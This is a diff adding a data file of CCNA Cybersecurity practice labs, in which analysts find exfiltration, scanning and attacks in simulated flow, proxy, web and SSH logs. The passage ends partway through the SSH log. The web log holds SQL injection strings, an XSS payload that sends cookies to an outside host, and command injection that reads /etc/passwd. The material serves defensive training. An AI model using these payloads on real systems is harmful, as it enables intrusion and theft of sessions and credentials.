@@ -1,0 +1,2443 @@
+# The practice labs and tests of the CCNA Cybersecurity guides. A guide shows a lab with
+# {{ <rhel_lab id="ccnacbr-flows" /> }}, a short test with {{ <quiz id="ccnacbr-flows" /> }}, and the full practice exam
+# with {{ <full_exam track="ccnacbr" /> }}. Restart zola serve after changing this file, then run mise run test.
+#
+# The exam topics are Cisco's, for 200-201 CCNACBR v1.2. The tasks and questions are original. Never add real exam
+# questions: Cisco's are confidential.
+#
+# data/rhcsa.toml explains how a lab is written, and data/ccnaauto.toml explains `needs`, `said` and `section`.
+# These labs also have:
+#   captures  practice captures, certificates and files from static/js/soc-captures.js. They're put in /srv/lab.
+#
+# Every name ends in .example or example.com, and every outside address is from the ranges that are kept for
+# documentation. Nothing here is real malware.
+
+seconds = 72
+full = 100
+exam_page = "@/blog/2026/ccna_cybersecurity_practice_exam.md"
+
+# What the guides say under a lab, and around a test.
+lab_note = "This computer, its logs and its captures are made up for practice, and simulated in your browser."
+quiz_note = "They're original, not Cisco's. There are multiple-choice and matching questions."
+score_note = "Cisco doesn't publish how it scores the real exam or what the pass mark is."
+exam_link = "For every topic at once, take the"
+exam_name = "CCNA Cybersecurity practice exam"
+
+[[versions]]
+id = "section"
+name = "v1.2"
+when = "exam 200-201 CCNACBR"
+until = "2099-12-31"
+sections = [
+    { name = "Security concepts", share = 20 },
+    { name = "Security monitoring", share = 25 },
+    { name = "Host-based analysis", share = 20 },
+    { name = "Network intrusion analysis", share = 20 },
+    { name = "Security policies and procedures", share = 15 },
+]
+
+[setups]
+analyst = '''
+useradd analyst
+'''
+
+[[labs]]
+id = "ccnacbr-flows"
+title = "Find who's sending too much"
+intro = """Your router sends flow records to this computer, and the web proxy keeps a log. Yesterday's are in your home directory. The flow records are from the internet side of the proxy, which keeps each computer's own address. The last number in `proxy.log` is the bytes that the computer sent. Something left the network overnight, and somebody was looking around at lunchtime. Write each answer in the file that the task names."""
+user = "analyst"
+consoles = ["soc"]
+
+[labs.servers.soc]
+setup = ["analyst", '''
+cat > /home/analyst/flows.csv <<'END'
+start,duration,protocol,source,source_port,destination,destination_port,packets,bytes
+2027-02-08T02:11:00,350.3,tcp,10.20.30.44,51000,198.51.100.210,443,294527,412338104
+2027-02-08T02:26:07,585.9,tcp,10.20.30.44,51003,198.51.100.210,443,467943,655120933
+2027-02-08T02:48:14,347.6,tcp,10.20.30.44,51006,198.51.100.210,443,427146,598004417
+2027-02-08T08:18:22,17.1,tcp,10.20.30.22,55375,203.0.113.35,443,27,47428
+2027-02-08T08:21:08,0.0,udp,10.20.30.15,63274,10.20.40.53,53,1,66
+2027-02-08T08:33:07,35.0,tcp,10.20.30.44,49742,203.0.113.20,443,56,39211
+2027-02-08T08:46:33,26.6,tcp,10.20.30.15,61721,203.0.113.20,443,41,35756
+2027-02-08T08:47:32,0.0,udp,10.20.30.15,56780,10.20.40.53,53,1,76
+2027-02-08T08:50:37,0.0,udp,10.20.30.22,59146,10.20.40.53,53,1,73
+2027-02-08T08:53:18,21.4,tcp,10.20.30.22,54341,198.51.100.80,443,52,24598
+2027-02-08T08:59:14,23.3,tcp,10.20.30.44,56616,203.0.113.20,443,49,9487
+2027-02-08T09:43:35,0.9,tcp,10.20.30.61,51500,203.0.113.20,443,29,26518
+2027-02-08T09:45:52,6.1,tcp,10.20.30.44,63295,198.51.100.80,443,45,31101
+2027-02-08T09:55:21,29.1,tcp,10.20.30.15,60805,203.0.113.20,443,46,41276
+2027-02-08T10:02:19,20.0,tcp,10.20.30.22,56952,198.51.100.80,443,58,11326
+2027-02-08T10:07:55,32.6,tcp,10.20.30.44,58974,203.0.113.20,443,41,14004
+2027-02-08T10:08:01,27.7,tcp,10.20.30.15,57352,203.0.113.35,443,49,35069
+2027-02-08T10:15:08,32.5,tcp,10.20.30.15,57496,203.0.113.20,443,21,27460
+2027-02-08T10:36:00,22.4,tcp,10.20.30.61,63208,203.0.113.35,443,35,10045
+2027-02-08T10:43:51,4.8,tcp,10.20.30.22,62248,203.0.113.20,443,56,26133
+2027-02-08T11:04:19,38.8,tcp,10.20.30.22,56433,203.0.113.20,443,15,6662
+2027-02-08T11:07:58,9.9,tcp,10.20.30.61,49395,203.0.113.20,443,26,23694
+2027-02-08T11:18:50,33.2,tcp,10.20.30.15,57848,198.51.100.80,443,13,40534
+2027-02-08T11:36:49,24.6,tcp,10.20.30.22,63005,203.0.113.35,443,51,35518
+2027-02-08T11:42:21,16.8,tcp,10.20.30.61,58842,203.0.113.35,443,12,20123
+2027-02-08T11:44:53,9.9,tcp,10.20.30.31,53226,198.51.100.80,443,23,34277
+2027-02-08T11:53:30,36.8,tcp,10.20.30.22,62081,198.51.100.80,443,16,2647
+2027-02-08T12:08:40,9.2,tcp,10.20.30.44,52435,203.0.113.35,443,11,30443
+2027-02-08T12:19:02,36.1,tcp,10.20.30.61,55410,203.0.113.35,443,54,8653
+2027-02-08T12:24:55,9.5,tcp,10.20.30.44,49527,203.0.113.20,443,52,18682
+2027-02-08T12:24:59,14.9,tcp,10.20.30.15,64905,203.0.113.20,443,45,21646
+2027-02-08T12:26:11,18.2,tcp,10.20.30.15,57309,203.0.113.35,443,44,13798
+2027-02-08T12:37:03,33.6,tcp,10.20.30.44,53604,198.51.100.80,443,18,5697
+2027-02-08T12:43:52,26.0,tcp,10.20.30.44,49309,198.51.100.80,443,26,41384
+2027-02-08T12:44:01,0.0,udp,10.20.30.15,64215,10.20.40.53,53,1,85
+2027-02-08T12:58:55,16.9,tcp,10.20.30.31,61393,203.0.113.20,443,31,22225
+2027-02-08T13:05:02,0.0,tcp,10.20.30.61,40822,10.20.40.80,21,1,44
+2027-02-08T13:05:02,0.0,tcp,10.20.30.61,40822,10.20.40.80,22,1,44
+2027-02-08T13:05:02,0.0,tcp,10.20.30.61,40822,10.20.40.80,23,1,44
+2027-02-08T13:05:02,0.0,tcp,10.20.30.61,40822,10.20.40.80,25,1,44
+2027-02-08T13:05:02,0.0,tcp,10.20.30.61,40822,10.20.40.80,80,1,44
+2027-02-08T13:05:02,0.0,tcp,10.20.30.61,40822,10.20.40.80,110,1,44
+2027-02-08T13:05:03,0.0,tcp,10.20.30.61,40822,10.20.40.80,135,1,44
+2027-02-08T13:05:03,0.0,tcp,10.20.30.61,40822,10.20.40.80,139,1,44
+2027-02-08T13:05:03,0.0,tcp,10.20.30.61,40822,10.20.40.80,143,1,44
+2027-02-08T13:05:03,0.0,tcp,10.20.30.61,40822,10.20.40.80,443,1,44
+2027-02-08T13:05:03,0.0,tcp,10.20.30.61,40822,10.20.40.80,445,1,44
+2027-02-08T13:05:03,0.0,tcp,10.20.30.61,40822,10.20.40.80,1433,1,44
+2027-02-08T13:05:04,0.0,tcp,10.20.30.61,40822,10.20.40.80,3306,1,44
+2027-02-08T13:05:04,0.0,tcp,10.20.30.61,40822,10.20.40.80,3389,1,44
+2027-02-08T13:05:04,0.0,tcp,10.20.30.61,40822,10.20.40.80,5900,1,44
+2027-02-08T13:05:04,0.0,tcp,10.20.30.61,40822,10.20.40.80,8080,1,44
+2027-02-08T13:10:44,8.2,tcp,10.20.30.61,52959,198.51.100.80,443,28,35654
+2027-02-08T13:10:49,17.5,tcp,10.20.30.31,52996,203.0.113.20,443,16,28076
+2027-02-08T13:27:32,0.0,udp,10.20.30.31,52842,10.20.40.53,53,1,71
+2027-02-08T13:30:22,23.5,tcp,10.20.30.31,60227,198.51.100.80,443,35,14037
+2027-02-08T13:32:53,0.0,udp,10.20.30.31,56319,10.20.40.53,53,1,67
+2027-02-08T13:33:17,0.0,udp,10.20.30.22,60423,10.20.40.53,53,1,70
+2027-02-08T13:40:46,8.1,tcp,10.20.30.44,51660,198.51.100.80,443,30,35850
+2027-02-08T13:41:23,33.3,tcp,10.20.30.61,55046,203.0.113.35,443,58,20587
+2027-02-08T13:56:58,0.0,udp,10.20.30.31,62773,10.20.40.53,53,1,64
+2027-02-08T13:58:50,3.0,tcp,10.20.30.31,63998,198.51.100.80,443,40,47160
+2027-02-08T13:59:03,16.0,tcp,10.20.30.44,51922,203.0.113.20,443,50,2879
+2027-02-08T14:36:13,3.8,tcp,10.20.30.44,64412,198.51.100.80,443,38,38153
+2027-02-08T14:45:56,13.0,tcp,10.20.30.31,64060,203.0.113.20,443,33,15858
+2027-02-08T14:46:11,12.1,tcp,10.20.30.61,54531,203.0.113.20,443,31,1392
+2027-02-08T14:46:21,0.0,udp,10.20.30.31,54554,10.20.40.53,53,1,64
+2027-02-08T15:06:24,4.4,tcp,10.20.30.31,51028,203.0.113.35,443,32,6719
+2027-02-08T15:21:06,37.5,tcp,10.20.30.31,57199,203.0.113.20,443,53,10934
+2027-02-08T15:21:29,5.9,tcp,10.20.30.22,50254,198.51.100.80,443,42,3655
+2027-02-08T15:24:40,2.7,tcp,10.20.30.31,59360,203.0.113.20,443,32,8260
+2027-02-08T15:24:59,0.0,udp,10.20.30.22,61073,10.20.40.53,53,1,63
+2027-02-08T15:52:24,0.0,udp,10.20.30.15,54441,10.20.40.53,53,1,87
+2027-02-08T15:53:10,11.0,tcp,10.20.30.44,56076,198.51.100.80,443,57,8870
+2027-02-08T15:54:25,0.0,udp,10.20.30.31,64360,10.20.40.53,53,1,80
+2027-02-08T16:45:32,15.1,tcp,10.20.30.22,52364,203.0.113.35,443,53,4069
+2027-02-08T16:58:53,11.8,tcp,10.20.30.61,62376,203.0.113.35,443,40,18803
+END
+cat > /home/analyst/proxy.log <<'END'
+2027-02-08T02:11:00 10.20.30.44 CONNECT files.drop-box-share.example:443 200 412338104
+2027-02-08T02:26:07 10.20.30.44 CONNECT files.drop-box-share.example:443 200 655120933
+2027-02-08T02:48:14 10.20.30.44 CONNECT files.drop-box-share.example:443 200 598004417
+2027-02-08T08:18:22 10.20.30.22 CONNECT mail.example.com:443 200 47428
+2027-02-08T08:33:07 10.20.30.44 CONNECT www.news.example:443 200 39211
+2027-02-08T08:46:33 10.20.30.15 CONNECT www.news.example:443 200 35756
+2027-02-08T08:53:18 10.20.30.22 CONNECT docs.example.com:443 200 24598
+2027-02-08T08:59:14 10.20.30.44 CONNECT www.news.example:443 200 9487
+2027-02-08T09:43:35 10.20.30.61 CONNECT www.news.example:443 200 26518
+2027-02-08T09:45:52 10.20.30.44 CONNECT docs.example.com:443 200 31101
+2027-02-08T09:55:21 10.20.30.15 CONNECT www.news.example:443 200 41276
+2027-02-08T10:02:19 10.20.30.22 CONNECT docs.example.com:443 200 11326
+2027-02-08T10:07:55 10.20.30.44 CONNECT www.news.example:443 200 14004
+2027-02-08T10:08:01 10.20.30.15 CONNECT mail.example.com:443 200 35069
+2027-02-08T10:15:08 10.20.30.15 CONNECT www.news.example:443 200 27460
+2027-02-08T10:36:00 10.20.30.61 CONNECT mail.example.com:443 200 10045
+2027-02-08T10:43:51 10.20.30.22 CONNECT www.news.example:443 200 26133
+2027-02-08T11:04:19 10.20.30.22 CONNECT www.news.example:443 200 6662
+2027-02-08T11:07:58 10.20.30.61 CONNECT www.news.example:443 200 23694
+2027-02-08T11:18:50 10.20.30.15 CONNECT docs.example.com:443 200 40534
+2027-02-08T11:36:49 10.20.30.22 CONNECT mail.example.com:443 200 35518
+2027-02-08T11:42:21 10.20.30.61 CONNECT mail.example.com:443 200 20123
+2027-02-08T11:44:53 10.20.30.31 CONNECT docs.example.com:443 200 34277
+2027-02-08T11:53:30 10.20.30.22 CONNECT docs.example.com:443 200 2647
+2027-02-08T12:08:40 10.20.30.44 CONNECT mail.example.com:443 200 30443
+2027-02-08T12:19:02 10.20.30.61 CONNECT mail.example.com:443 200 8653
+2027-02-08T12:24:55 10.20.30.44 CONNECT www.news.example:443 200 18682
+2027-02-08T12:24:59 10.20.30.15 CONNECT www.news.example:443 200 21646
+2027-02-08T12:26:11 10.20.30.15 CONNECT mail.example.com:443 200 13798
+2027-02-08T12:37:03 10.20.30.44 CONNECT docs.example.com:443 200 5697
+2027-02-08T12:43:52 10.20.30.44 CONNECT docs.example.com:443 200 41384
+2027-02-08T12:58:55 10.20.30.31 CONNECT www.news.example:443 200 22225
+2027-02-08T13:10:44 10.20.30.61 CONNECT docs.example.com:443 200 35654
+2027-02-08T13:10:49 10.20.30.31 CONNECT www.news.example:443 200 28076
+2027-02-08T13:30:22 10.20.30.31 CONNECT docs.example.com:443 200 14037
+2027-02-08T13:40:46 10.20.30.44 CONNECT docs.example.com:443 200 35850
+2027-02-08T13:41:23 10.20.30.61 CONNECT mail.example.com:443 200 20587
+2027-02-08T13:58:50 10.20.30.31 CONNECT docs.example.com:443 200 47160
+2027-02-08T13:59:03 10.20.30.44 CONNECT www.news.example:443 200 2879
+2027-02-08T14:36:13 10.20.30.44 CONNECT docs.example.com:443 200 38153
+2027-02-08T14:45:56 10.20.30.31 CONNECT www.news.example:443 200 15858
+2027-02-08T14:46:11 10.20.30.61 CONNECT www.news.example:443 200 1392
+2027-02-08T15:06:24 10.20.30.31 CONNECT mail.example.com:443 200 6719
+2027-02-08T15:21:06 10.20.30.31 CONNECT www.news.example:443 200 10934
+2027-02-08T15:21:29 10.20.30.22 CONNECT docs.example.com:443 200 3655
+2027-02-08T15:24:40 10.20.30.31 CONNECT www.news.example:443 200 8260
+2027-02-08T15:53:10 10.20.30.44 CONNECT docs.example.com:443 200 8870
+2027-02-08T16:45:32 10.20.30.22 CONNECT mail.example.com:443 200 4069
+2027-02-08T16:58:53 10.20.30.61 CONNECT mail.example.com:443 200 18803
+END
+mkdir -p /home/analyst/answers
+chown -R analyst:analyst /home/analyst
+''']
+
+[[labs.tasks]]
+on = "soc"
+text = '''Look at the first few lines of `flows.csv`, so that you know what each column is.'''
+answer = '''
+head -5 flows.csv
+'''
+ran = 'flows\.csv'
+
+[[labs.tasks]]
+on = "soc"
+text = '''Add up the bytes that each source sent. Write the address that sent the most in `~/answers/source`.'''
+answer = '''
+awk -F, '{sent[$4] += $9} END {for (ip in sent) print sent[ip], ip}' flows.csv | sort -n
+echo 10.20.30.44 > ~/answers/source
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/source)" in '10.20.30.44') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''Find that computer's biggest flows. Write the address they went to in `~/answers/destination`.'''
+answer = '''
+grep ',10.20.30.44,' flows.csv | sort -t, -k9 -n | tail -3
+echo 198.51.100.210 > ~/answers/destination
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/destination)" in '198.51.100.210') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''A flow record has no names in it, but the proxy's log does. Find the same transfers in `proxy.log`, and write the name of the site in `~/answers/site`.'''
+answer = '''
+grep 10.20.30.44 proxy.log | grep T02
+echo files.drop-box-share.example > ~/answers/site
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/site)" in 'files.drop-box-share.example'|'files.drop-box-share.example:443') true ;; *) false ;; esac
+'''
+
+[[labs.tasks]]
+on = "soc"
+text = '''One computer tried many ports on the same server, with one packet each. Write its address in `~/answers/scanner`.'''
+answer = '''
+awk -F, '$8 == 1 && $3 == "tcp" {print $4, $6}' flows.csv | sort | uniq -c
+echo 10.20.30.61 > ~/answers/scanner
+'''
+check = '''
+case "$(tr -d ' \n' < /home/analyst/answers/scanner)" in '10.20.30.61') true ;; *) false ;; esac
+'''
+
+[[labs]]
+id = "ccnacbr-attacks"
+title = "Spot four attacks in two logs"
+intro = """`access.log` is from a web server, and `secure` is its login log. Between them they hold four different attacks. Web addresses are written with codes: `%27` is a quote, `%20` is a space, `%3C` is `<` and `%3E` is `>`."""
+user = "analyst"
+consoles = ["soc"]
+
+[labs.servers.soc]
+setup = ["analyst", '''
+cat > /home/analyst/access.log <<'END'
+192.0.2.77 - - [08/Feb/2027:09:02:12 +0000] "GET /products?id=7 HTTP/1.1" 200 6406 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:02:23 +0000] "GET /products?id=7 HTTP/1.1" 200 5351 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:02:29 +0000] "GET /search?q=blue+cable HTTP/1.1" 200 5684 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:03:54 +0000] "GET /search?q=switch HTTP/1.1" 200 3297 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:04:09 +0000] "GET /contact HTTP/1.1" 200 7296 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:05:36 +0000] "GET /search?q=switch HTTP/1.1" 200 6020 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:07:15 +0000] "GET /products HTTP/1.1" 200 8309 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:08:28 +0000] "GET /comment?id=12 HTTP/1.1" 200 1025 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:11:52 +0000] "GET /search?q=switch HTTP/1.1" 200 7715 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:14:51 +0000] "GET /comment?id=12 HTTP/1.1" 200 4652 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:15:23 +0000] "GET /search?q=blue+cable HTTP/1.1" 200 7181 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:18:09 +0000] "GET /search?q=switch HTTP/1.1" 200 5036 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:19:44 +0000] "GET /products?id=7 HTTP/1.1" 200 6900 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:20:35 +0000] "GET /contact HTTP/1.1" 200 872 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.45 - - [08/Feb/2027:09:21:10 +0000] "GET /products?id=7%27 HTTP/1.1" 500 611 "-" "sqlmap/1.9"
+203.0.113.45 - - [08/Feb/2027:09:21:19 +0000] "GET /products?id=7%27%20OR%20%271%27%3D%271 HTTP/1.1" 200 48210 "-" "sqlmap/1.9"
+192.0.2.14 - - [08/Feb/2027:09:21:27 +0000] "GET / HTTP/1.1" 200 772 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.45 - - [08/Feb/2027:09:21:28 +0000] "GET /products?id=7%27%20UNION%20SELECT%20name,password%20FROM%20users-- HTTP/1.1" 200 9127 "-" "sqlmap/1.9"
+203.0.113.9 - - [08/Feb/2027:09:23:41 +0000] "GET / HTTP/1.1" 200 2846 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:24:41 +0000] "GET /comment?id=12 HTTP/1.1" 200 3829 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:24:55 +0000] "GET /images/logo.png HTTP/1.1" 200 6590 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:25:01 +0000] "GET /search?q=switch HTTP/1.1" 200 5559 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:30:38 +0000] "GET /search?q=switch HTTP/1.1" 200 7471 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:31:00 +0000] "GET /contact HTTP/1.1" 200 7104 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:33:00 +0000] "POST /comment HTTP/1.1" 200 3336 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.173 - - [08/Feb/2027:09:33:41 +0000] "GET /search?q=%3Cscript%3Edocument.location%3D%27http://198.51.100.173/%27%2Bdocument.cookie%3C/script%3E HTTP/1.1" 200 2204 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:33:56 +0000] "GET /products HTTP/1.1" 200 8679 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:34:07 +0000] "GET /products?id=7 HTTP/1.1" 200 8886 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.14 - - [08/Feb/2027:09:34:17 +0000] "GET /images/logo.png HTTP/1.1" 200 6367 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.14 - - [08/Feb/2027:09:34:25 +0000] "GET /products HTTP/1.1" 200 5601 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:37:18 +0000] "GET /search?q=switch HTTP/1.1" 200 2893 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+198.51.100.61 - - [08/Feb/2027:09:38:11 +0000] "GET /contact HTTP/1.1" 200 4469 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.14 - - [08/Feb/2027:09:38:25 +0000] "GET /search?q=switch HTTP/1.1" 200 2673 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:38:30 +0000] "GET /products HTTP/1.1" 200 6606 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.14 - - [08/Feb/2027:09:39:29 +0000] "GET /images/logo.png HTTP/1.1" 200 7978 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.201 - - [08/Feb/2027:09:44:05 +0000] "GET /status?host=127.0.0.1 HTTP/1.1" 200 340 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.201 - - [08/Feb/2027:09:44:31 +0000] "GET /status?host=127.0.0.1;id HTTP/1.1" 200 398 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:44:38 +0000] "GET /images/logo.png HTTP/1.1" 200 2725 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.201 - - [08/Feb/2027:09:45:02 +0000] "GET /status?host=127.0.0.1;cat%20/etc/passwd HTTP/1.1" 200 2871 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.14 - - [08/Feb/2027:09:49:41 +0000] "GET /products HTTP/1.1" 200 4147 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:50:08 +0000] "GET /images/logo.png HTTP/1.1" 200 1498 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.142 - - [08/Feb/2027:09:50:15 +0000] "POST /comment HTTP/1.1" 200 2317 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:50:21 +0000] "GET /contact HTTP/1.1" 200 5588 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:51:09 +0000] "GET /products HTTP/1.1" 200 1333 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:51:25 +0000] "GET /images/logo.png HTTP/1.1" 200 1132 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:52:20 +0000] "POST /comment HTTP/1.1" 200 8296 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:53:28 +0000] "GET /contact HTTP/1.1" 200 4772 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:54:33 +0000] "GET /products HTTP/1.1" 200 728 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+203.0.113.9 - - [08/Feb/2027:09:55:35 +0000] "GET /images/logo.png HTTP/1.1" 200 8522 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.14 - - [08/Feb/2027:09:56:40 +0000] "GET /products HTTP/1.1" 200 3525 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+192.0.2.77 - - [08/Feb/2027:09:57:34 +0000] "GET /search?q=blue+cable HTTP/1.1" 200 8312 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:140.0) Gecko/20100101 Firefox/140.0"
+END
+cat > /home/analyst/secure <<'END'
+Feb  8 08:55:12 web1 sshd-session[2090]: Accepted publickey for kim from 10.20.30.15 port 50112 ssh2: ED25519 SHA256:3Vq0cS1yq0o1G0rjv8fJ2lq0mXk1nPp7eT5w9uB4aZc
+Feb  8 09:02:40 web1 sshd-session[2362]: Failed password for kim from 10.20.30.15 port 50140 ssh2
+Feb  8 09:02:47 web1 sshd-session[2362]: Accepted password for kim from 10.20.30.15 port 50140 ssh2
+Feb  8 09:10:00 web1 sshd-session[3748]: Failed password for root from 198.51.100.99 port 41000 ssh2
+Feb  8 09:10:03 web1 sshd-session[4695]: Failed password for admin from 198.51.100.99 port 41007 ssh2
+Feb  8 09:10:06 web1 sshd-session[4594]: Failed password for invalid user test from 198.51.100.99 port 41014 ssh2
+Feb  8 09:10:09 web1 sshd-session[2765]: Failed password for invalid user oracle from 198.51.100.99 port 41021 ssh2
+Feb  8 09:10:12 web1 sshd-session[5395]: Failed password for backup from 198.51.100.99 port 41028 ssh2
+Feb  8 09:10:15 web1 sshd-session[3921]: Failed password for invalid user guest from 198.51.100.99 port 41035 ssh2
+Feb  8 09:10:18 web1 sshd-session[8936]: Failed password for root from 198.51.100.99 port 41042 ssh2
+Feb  8 09:10:21 web1 sshd-session[2003]: Failed password for admin from 198.51.100.99 port 41049 ssh2
+Feb  8 09:10:24 web1 sshd-session[7583]: Failed password for invalid user test from 198.51.100.99 port 41056 ssh2
+Feb  8 09:10:27 web1 sshd-session[2785]: Failed password for invalid user oracle from 198.51.100.99 port 41063 ssh2
+Feb  8 09:10:30 web1 sshd-session[6229]: Failed password for backup from 198.51.100.99 port 41070 ssh2
+Feb  8 09:10:33 web1 sshd-session[6185]: Failed password for invalid user guest from 198.51.100.99 port 41077 ssh2
+Feb  8 09:10:36 web1 sshd-session[3659]: Failed password for root from 198.51.100.99 port 41084 ssh2
+Feb  8 09:10:39 web1 sshd-session[5944]: Failed password for admin from 198.51.100.99 port 41091 ssh2
+Feb  8 09:10:42 web1 sshd-session[8193]: Failed password for invalid user test from 198.51.100.99 port 41098 ssh2
+Feb  8 09:10:45 web1 sshd-session[7872]: Failed password for invalid user oracle from 198.51.100.99 port 41105 ssh2
+Feb  8 09:10:48 web1 sshd-session[8710]: Failed password for backup from 198.51.100.99 port 41112 ssh2
+Feb  8 09:10:51 web1 sshd-session[5453]: Failed password for invalid user guest from 198.51.100.99 port 41119 ssh2
+Feb  8 09:10:54 web1 sshd-session[2916]: Failed password for root from 198.51.100.99 port 41126 ssh2
+Feb  8 09:10:57 web1 sshd-session[5482]: Failed password for admin from 198.51.100.99 port 41133 ssh2
